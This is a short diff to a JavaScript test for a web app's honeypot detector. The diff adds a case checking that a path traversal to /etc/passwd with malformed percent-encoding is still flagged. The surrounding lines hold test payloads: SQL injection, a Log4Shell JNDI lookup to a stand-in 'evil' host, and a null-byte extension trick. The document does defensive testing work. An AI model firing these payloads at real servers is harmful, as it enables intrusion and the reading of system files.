@@ -70,6 +70,7 @@ test("security: betaHoneypots serve decoy links, inject HTML decoys, and catch e
   await get(app, "6.6.6.10", "?q=1+union+select+password");
   await get(app, "6.6.6.11", "?x=${jndi:ldap://evil/a}");
   await get(app, "6.6.6.12", "?f=x%00.png");
+  await get(app, "6.6.6.13", "..%2fetc/passwd?%ZZ"); // a malformed query does not hide the path
   await get(app, "6.6.7.1", "?file=../img/x.png");
   await settle();
   const patternReports = reports(app).filter((r) => r.reason.startsWith("suspicious pattern:"));
@@ -77,6 +78,7 @@ test("security: betaHoneypots serve decoy links, inject HTML decoys, and catch e
     ["6.6.6.10", 20],
     ["6.6.6.11", 20],
     ["6.6.6.12", 20],
+    ["6.6.6.13", 20],
     ["6.6.6.7", 20],
     ["6.6.6.8", 20],
     ["6.6.6.9", 20],
